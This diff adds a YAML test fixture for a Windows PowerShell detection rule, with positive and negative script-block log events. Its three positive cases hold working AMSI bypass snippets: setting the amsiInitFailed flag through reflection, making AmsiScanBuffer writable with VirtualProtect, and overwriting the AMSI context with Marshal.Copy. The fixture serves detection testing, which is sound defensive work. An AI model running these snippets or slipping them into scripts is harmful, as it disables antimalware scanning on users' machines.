@@ -1,0 +1,68 @@
+rule_id: "4b1f8c3d-7e92-4a51-b8c4-6e2a9d1f3b85"
+logsource:
+  product: windows
+  category: ps_script
+
+positive_cases:
+  - name: "AMSI bypass via .NET Reflection (amsiInitFailed)"
+    source: "Sanitized Atomic Red Team T1685 (legacy T1562.001) / PowerShell EID 4104"
+    event:
+      Channel: "Microsoft-Windows-PowerShell/Operational"
+      EventID: 4104
+      Computer: "WS-FIN-04.corp.example"
+      User: "CORP\\j.doe"
+      Path: ""
+      MessageNumber: 1
+      MessageTotal: 1
+      ScriptBlockText: "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+
+  - name: "AMSI bypass via in-memory AmsiScanBuffer VirtualProtect patching"
+    source: "Sanitized OTRF Security Datasets pattern / PowerShell EID 4104"
+    event:
+      Channel: "Microsoft-Windows-PowerShell/Operational"
+      EventID: 4104
+      Computer: "WS-FIN-04.corp.example"
+      User: "CORP\\j.doe"
+      Path: ""
+      MessageNumber: 1
+      MessageTotal: 1
+      ScriptBlockText: "$lib = [Win32]::LoadLibrary('amsi.dll'); $addr = [Win32]::GetProcAddress($lib, 'AmsiScanBuffer'); [Win32]::VirtualProtect($addr, [uint32]5, 0x40, [ref]$old)"
+
+  - name: "AMSI context corruption via Marshal.Copy"
+    source: "Synthetic in-memory AMSI context overwrite (PowerShell EID 4104)"
+    event:
+      Channel: "Microsoft-Windows-PowerShell/Operational"
+      EventID: 4104
+      Computer: "WS-DEV-09.corp.example"
+      User: "CORP\\a.smith"
+      Path: ""
+      MessageNumber: 1
+      MessageTotal: 1
+      ScriptBlockText: "$ctx = [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiContext','NonPublic,Static').GetValue($null); [System.Runtime.InteropServices.Marshal]::Copy($buf, 0, $ctx, 4)"
+
+negative_cases:
+  - name: "Benign signed PowerShell AD reporting module script block"
+    source: "Synthetic enterprise IT automation baseline"
+    rationale: "Routine Active Directory reporting script block has no AMSI tampering APIs."
+    event:
+      Channel: "Microsoft-Windows-PowerShell/Operational"
+      EventID: 4104
+      Computer: "WS-IT-01.corp.example"
+      User: "CORP\\it.admin"
+      Path: "C:\\Program Files\\CorpAdmin\\Modules\\Get-StaleAccounts.ps1"
+      MessageNumber: 1
+      MessageTotal: 1
+      ScriptBlockText: "Import-Module ActiveDirectory; Get-ADUser -Filter {Enabled -eq $true} | Select-Object SamAccountName, LastLogonDate"
+
+  - name: "Benign script mentioning VirtualProtect only in documentation comment"
+    source: "Synthetic Windows developer script baseline"
+    rationale: "Mentioning VirtualProtect alone without amsi.dll and AmsiScanBuffer must not alert."
+    event:
+      Channel: "Microsoft-Windows-PowerShell/Operational"
+      EventID: 4104
+      Computer: "WS-DEV-09.corp.example"
+      User: "CORP\\a.smith"
+      Path: "C:\\Users\\a.smith\\repos\\diagnostics\\Check-Memory.ps1"
+      MessageNumber: 1
+      MessageTotal: 1
+      ScriptBlockText: "# Note: VirtualProtect is used by JIT runtimes; query process working set instead\nGet-Process | Sort-Object WS -Descending | Select-Object -First 10"
